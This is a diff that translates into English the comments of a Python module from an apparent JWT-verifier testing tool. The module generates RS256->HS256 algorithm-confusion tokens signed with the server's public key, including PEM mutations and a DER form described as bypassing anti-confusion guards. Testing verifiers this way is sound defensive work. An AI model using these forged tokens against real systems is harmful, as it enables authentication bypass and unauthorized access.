@@ -1,13 +1,13 @@
-"""Ataque: confusion de algoritmo RS256 -> HS256.
+"""Attack: RS256 -> HS256 algorithm confusion.
 
-Si el servidor espera RS256 (firma asimetrica) pero su codigo elige el algoritmo
-a partir del header del token, un atacante puede cambiar el header a HS256 y
-firmar con HMAC usando la CLAVE PUBLICA del servidor como secreto. La clave
-publica es conocida, asi que no hace falta ningun secreto: es un bypass de
-autenticacion. Varios CVE de 2026 (PyJWT, libjwt) son justo esta familia.
+If the server expects RS256 (asymmetric signature) but its code picks the
+algorithm from the token header, an attacker can change the header to HS256 and
+sign with HMAC using the server's PUBLIC KEY as the secret. The public key is
+known, so no secret is needed: it is an authentication bypass. Several 2026 CVEs
+(PyJWT, libjwt) are exactly this family.
 
-clpip genera el token firmado de esta forma para comprobar que TU verificador
-fija el algoritmo y lo rechaza. Necesita la clave publica del verificador.
+clpip builds the token signed this way to check that YOUR verifier pins the
+algorithm and rejects it. It needs the verifier's public key.
 """
 
 from __future__ import annotations
@@ -17,11 +17,11 @@ from .base import Case, Context, register
 
 
 def _der_from_pem(pem: bytes) -> bytes | None:
-    """Reserializa la clave publica PEM a DER (SubjectPublicKeyInfo).
+    """Re-serialize the PEM public key to DER (SubjectPublicKeyInfo).
 
-    El formato DER como secreto HMAC es uno de los bypass documentados del guard
-    anti-confusion de PyJWT (CVE-2026-48526). Si la clave no se puede cargar se
-    devuelve None y la variante se omite.
+    The DER form as an HMAC secret is one of the documented bypasses of PyJWT's
+    anti-confusion guard (CVE-2026-48526). If the key cannot be loaded, returns
+    None and the variant is skipped.
     """
     try:
         from cryptography.hazmat.primitives import serialization
@@ -37,15 +37,15 @@ def _der_from_pem(pem: bytes) -> bytes | None:
 @register("alg_confusion")
 def generate(ctx: Context) -> list[Case]:
     if ctx.public_key_pem is None:
-        # Sin la clave publica no se puede construir el caso; se omite en vez
-        # de fallar, para que el resto de la bateria siga corriendo.
+        # Without the public key the case cannot be built; skip instead of
+        # failing, so the rest of the battery keeps running.
         return []
 
     cases: list[Case] = []
     pem = ctx.public_key_pem
 
-    # 1) PEM tal cual como secreto HMAC (el caso clasico; un guard antiguo
-    #    lo suele atrapar, pero sigue valiendo contra verificadores sin guard).
+    # 1) PEM as-is as the HMAC secret (the classic case; an old guard usually
+    #    catches it, but it still works against verifiers with no guard).
     for alg in ("HS256", "HS384", "HS512"):
         header = {"alg": alg, "typ": "JWT"}
         token = hmac_sign(header, ctx.sample.payload, pem, alg)
@@ -53,12 +53,12 @@ def generate(ctx: Context) -> list[Case]:
             category="alg_confusion",
             name=f"alg_confusion/pem_{alg}",
             token=token,
-            description=f"clave publica PEM usada como secreto {alg}",
+            description=f"PEM public key used as the {alg} secret",
             cve="CVE-2026-44699 / CVE-2026-48526",
         ))
 
-    # 2) Bypass del guard: mutaciones del PEM que algunos detectores no
-    #    reconocen como clave asimetrica (espacios, CRLF, sin salto final).
+    # 2) Guard bypass: PEM mutations that some detectors do not recognize as an
+    #    asymmetric key (spaces, CRLF, no trailing newline).
     mutations = {
         "no_trailing_newline": pem.rstrip(b"\n"),
         "crlf": pem.replace(b"\n", b"\r\n"),
@@ -71,11 +71,11 @@ def generate(ctx: Context) -> list[Case]:
             category="alg_confusion",
             name=f"alg_confusion/pem_{label}_HS256",
             token=token,
-            description=f"PEM mutado ({label}) como secreto HS256 (bypass de guard)",
+            description=f"mutated PEM ({label}) as the HS256 secret (guard bypass)",
             cve="CVE-2026-48526",
         ))
 
-    # 3) Bypass del guard: la clave publica en formato DER como secreto HMAC.
+    # 3) Guard bypass: the public key in DER form as the HMAC secret.
     der = _der_from_pem(pem)
     if der is not None:
         for alg in ("HS256", "HS384", "HS512"):
@@ -85,7 +85,7 @@ def generate(ctx: Context) -> list[Case]:
                 category="alg_confusion",
                 name=f"alg_confusion/der_{alg}",
                 token=token,
-                description=f"clave publica DER usada como secreto {alg} (bypass de guard)",
+                description=f"DER public key used as the {alg} secret (guard bypass)",
                 cve="CVE-2026-48526",
             ))
 
